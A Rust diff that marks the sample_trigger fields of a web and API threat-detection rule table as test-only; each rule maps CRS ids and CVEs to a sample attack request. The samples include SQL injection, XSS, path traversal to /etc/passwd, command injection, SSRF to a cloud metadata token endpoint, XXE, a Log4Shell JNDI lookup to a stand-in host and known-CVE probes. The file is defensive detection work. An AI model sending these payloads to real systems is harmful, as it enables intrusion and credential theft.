@@ -40,6 +40,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-942100",
         ],
         exclude_any: &["fdai-benign-doc"],
+        #[cfg(test)]
         sample_trigger: "GET /api/items?id=1 union select schema_name from information_schema.tables",
     },
     ThreatRuleSpec {
@@ -64,6 +65,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-942160",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /api/orders?id=1; select pg_sleep(5)--",
     },
     ThreatRuleSpec {
@@ -87,6 +89,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-942280",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /api/report query=select 1 into outfile '/tmp/probe.txt'",
     },
     ThreatRuleSpec {
@@ -111,6 +114,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-942550",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /api/login body={\"user\":{\"$ne\":null},\"pass\":{\"$ne\":\"\"}}",
     },
     ThreatRuleSpec {
@@ -134,6 +138,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-941100",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /search?q=<script>alert(document.domain)</script>",
     },
     ThreatRuleSpec {
@@ -157,6 +162,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-930100",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /download?file=../../../../etc/passwd",
     },
     ThreatRuleSpec {
@@ -181,6 +187,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-930130",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /.git/config HTTP/1.1 status=403",
     },
     ThreatRuleSpec {
@@ -204,6 +211,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-931100",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /index.php?include=http://untrusted.example/module.txt",
     },
     ThreatRuleSpec {
@@ -227,6 +235,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-932100",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /api/ping?host=127.0.0.1;cat /etc/passwd",
     },
     ThreatRuleSpec {
@@ -250,6 +259,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-933100",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /render?name={{7*7}} waf_rule=crs-933100",
     },
     ThreatRuleSpec {
@@ -272,6 +282,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-934100",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /api/prefs body={\"__proto__\":{\"isAdmin\":true}}",
     },
     ThreatRuleSpec {
@@ -295,6 +306,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-944100",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /api/session payload=rO0ABXNyAC9vcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnM=",
     },
     ThreatRuleSpec {
@@ -318,6 +330,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-921110",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "WAF alert: http_request_smuggling transfer-encoding: chunked content-length: 4",
     },
     ThreatRuleSpec {
@@ -340,6 +353,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-921120",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /redirect?url=/home%0d%0aset-cookie: sessionid=hijacked waf=crs-921120",
     },
     ThreatRuleSpec {
@@ -364,6 +378,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "0xa9fea9fe",
         ],
         exclude_any: &["azure-health", "kube-probe"],
+        #[cfg(test)]
         sample_trigger: "GET /proxy?target=http://169.254.169.254/metadata/identity/oauth2/token",
     },
     ThreatRuleSpec {
@@ -386,6 +401,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "xxe_injection_detected",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /xml/import body=<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]>",
     },
     ThreatRuleSpec {
@@ -407,6 +423,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "ldap_injection_detected",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /api/directory?user=admin)(|(uid=*))",
     },
     ThreatRuleSpec {
@@ -429,6 +446,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "returnurl=//attacker.",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /auth/callback?redirect_uri=https://evil.example/steal",
     },
     ThreatRuleSpec {
@@ -458,6 +476,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "application/x-httpd-php",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /api/upload filename=diagnostics.aspx waf=webshell",
     },
     ThreatRuleSpec {
@@ -484,6 +503,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "crs-913100",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /admin HTTP/1.1 user_agent=sqlmap/1.8.2 status=403",
     },
     // =========================================================================
@@ -508,6 +528,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cross_tenant_object_access_denied",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "API GW alert: bola_enumeration_detected tenant mismatch on /api/v1/invoices/99182",
     },
     ThreatRuleSpec {
@@ -531,6 +552,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "jwks_spoofing_attempt",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "AUTH gateway rejected token header {\"alg\":\"none\"} jwt_alg_none",
     },
     ThreatRuleSpec {
@@ -552,6 +574,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "\"is_global_admin\":true",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "PATCH /api/v1/profile body={\"role\":\"superadmin\"} mass_assignment_privilege_field",
     },
     ThreatRuleSpec {
@@ -573,6 +596,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "graphql_alias_batch_abuse",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /graphql alert=graphql_depth_limit_exceeded query=__schema{types{name}}",
     },
     ThreatRuleSpec {
@@ -595,6 +619,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "/spring/jolokia",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /actuator/heapdump status=403 bfla_admin_endpoint_probe",
     },
     ThreatRuleSpec {
@@ -616,6 +641,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "brute_force_login_spike",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "WAF BotManager: credential_stuffing_burst on /oauth/token (412 req/min)",
     },
     ThreatRuleSpec {
@@ -636,6 +662,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cors_origin_spoof_detected",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "Gateway audit: cors_origin_spoof_detected from unauthorized Origin header",
     },
     ThreatRuleSpec {
@@ -657,6 +684,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "/v1/internal/debug/pprof",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /v1/internal/debug/pprof status=403 shadow_api_probe_detected",
     },
     // =========================================================================
@@ -683,6 +711,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2021-44228",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /api/v1/login X-Api-Version: ${jndi:ldap://callback.example/a}",
     },
     ThreatRuleSpec {
@@ -704,6 +733,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "spring4shell_probe",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /app class.module.classLoader.resources.context.parent.pipeline.first.pattern=1",
     },
     ThreatRuleSpec {
@@ -726,6 +756,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2025-0282",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /api/v1/totp/user-backup-code/../../system/maintenance/archiving",
     },
     ThreatRuleSpec {
@@ -749,6 +780,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2024-0012",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /ssl-vpn/hipreport.esp Cookie: SESSID=/../../../opt/panlogs/tmp/device_telemetry",
     },
     ThreatRuleSpec {
@@ -771,6 +803,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2024-47575",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /remote/fgt_lang?lang=/../../../..//////////dev/cmdb/sslvpn_websession",
     },
     ThreatRuleSpec {
@@ -792,6 +825,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2023-4966",
         ],
         exclude_any: &["benign-oidc-check"],
+        #[cfg(test)]
         sample_trigger: "GET /oauth/idp/.well-known/openid-configuration alert=citrix_bleed_oversized_host",
     },
     ThreatRuleSpec {
@@ -814,6 +848,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2023-22515",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /server-info.action?bootstrapStatusProvider.applicationConfig.setupComplete=false",
     },
     ThreatRuleSpec {
@@ -835,6 +870,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2023-34362",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /moveitisapi/moveitisapi.dll action=m2 guestaccess human2.aspx",
     },
     ThreatRuleSpec {
@@ -857,6 +893,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2022-41040",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /autodiscover/autodiscover.json?a@b.c/powershell status=401",
     },
     ThreatRuleSpec {
@@ -878,6 +915,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2024-27198",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /hax?jsp=/app/rest/users;.jsp status=200",
     },
     ThreatRuleSpec {
@@ -899,6 +937,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2024-36401",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /geoserver/wfs?service=WFS&request=GetPropertyValue&valueReference=exec",
     },
     ThreatRuleSpec {
@@ -920,6 +959,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2024-23897",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /cli?remoting=false jenkins_cli_args4j_read @/etc/passwd",
     },
     ThreatRuleSpec {
@@ -941,6 +981,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2023-29357",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /_layouts/15/ToolPane.aspx?DisplayMode=Edit referer=/_layouts/SignOut.aspx",
     },
     ThreatRuleSpec {
@@ -958,6 +999,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
         all_of: &[],
         any_of: &["/setupwizard.aspx/", "cve-2024-1709"],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /SetupWizard.aspx/probe status=200",
     },
     ThreatRuleSpec {
@@ -980,6 +1022,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2025-31161",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "POST /WebInterface/function/ c2f=1 <INCLUDE>users/MainUsers/groups.XML</INCLUDE>",
     },
     ThreatRuleSpec {
@@ -1001,6 +1044,7 @@ pub(super) const RULES_WEB_API_KEV: &[ThreatRuleSpec] = &[
             "cve-2025-29927",
         ],
         exclude_any: &[],
+        #[cfg(test)]
         sample_trigger: "GET /admin/panel x-middleware-subrequest: middleware:middleware:middleware",
     },
 ];
